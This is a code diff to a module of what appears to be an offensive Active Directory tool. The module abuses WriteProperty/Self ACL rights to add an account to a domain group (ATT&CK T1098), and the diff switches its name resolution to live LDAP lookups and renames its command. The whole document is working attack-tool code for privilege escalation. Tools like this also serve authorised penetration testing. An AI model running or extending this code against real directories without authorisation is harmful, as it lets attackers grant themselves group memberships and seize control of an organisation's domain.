@@ -1,4 +1,4 @@
-"""access.acl.add-member — abuse WriteProperty/Self on a group's `member`
+"""rpc.add-member — abuse WriteProperty/Self on a group's `member`
 attribute to add a principal to a group (DESIGN.md §5.6 "ACL abuse").
 Mirrors `net rpc group addmem` / PowerView's Add-DomainGroupMember /
 bloodyAD's `add groupMember`.
@@ -16,7 +16,7 @@ from froot.domains.ad.proto.ldap_client import LdapClient
 
 
 class AddGroupMemberModule(Module):
-    id = "access.acl.add-member"
+    id = "rpc.add-member"
     phase = Phase.ACCESS
     attack_ids = ("T1098",)
     impact = Impact.STATE_CHANGING
@@ -28,17 +28,22 @@ class AddGroupMemberModule(Module):
         (("--member",), {"required": True, "help": "account to add as a member (sAMAccountName or DN)"}),
     )
 
-    def _resolve(self, ctx: ModuleContext, name: str) -> str:
-        node = ctx.graph.find_node_by_name(name)
-        return node.id if node else name
+    def help_text(self) -> str:
+        # See SetPasswordModule.help_text() — same "rpc" display-name patch.
+        return super().help_text().replace(f"froot {self.phase.value} ", "froot rpc ", 1)
+
+    def _resolve(self, client: LdapClient, name: str) -> str:
+        # Resolved live over LDAP on every call (LdapClient.resolve_dn) —
+        # no dependency on the local graph db / a prior `enum` run. A "="
+        # means the operator already passed a DN directly.
+        return name if "=" in name else client.resolve_dn(name)
 
     def run(self, ctx: ModuleContext) -> ModuleResult:
         target = ctx.require_target()
-        group_dn = self._resolve(ctx, ctx.params["group"])
-        member_dn = self._resolve(ctx, ctx.params["member"])
-
         client = LdapClient(target, ctx.auth).connect()
         try:
+            group_dn = self._resolve(client, ctx.params["group"])
+            member_dn = self._resolve(client, ctx.params["member"])
             client.add_group_member(member_dn, group_dn)
         finally:
             client.close()
@@ -54,8 +59,13 @@ class AddGroupMemberModule(Module):
         )
 
     def dry_run(self, ctx: ModuleContext) -> ModuleResult:
-        group_dn = self._resolve(ctx, ctx.params["group"])
-        member_dn = self._resolve(ctx, ctx.params["member"])
+        target = ctx.require_target()
+        client = LdapClient(target, ctx.auth).connect()
+        try:
+            group_dn = self._resolve(client, ctx.params["group"])
+            member_dn = self._resolve(client, ctx.params["member"])
+        finally:
+            client.close()
         return ModuleResult(
             findings=[
                 Finding(summary=f"would add '{member_dn}' to group '{group_dn}' (no write performed)")
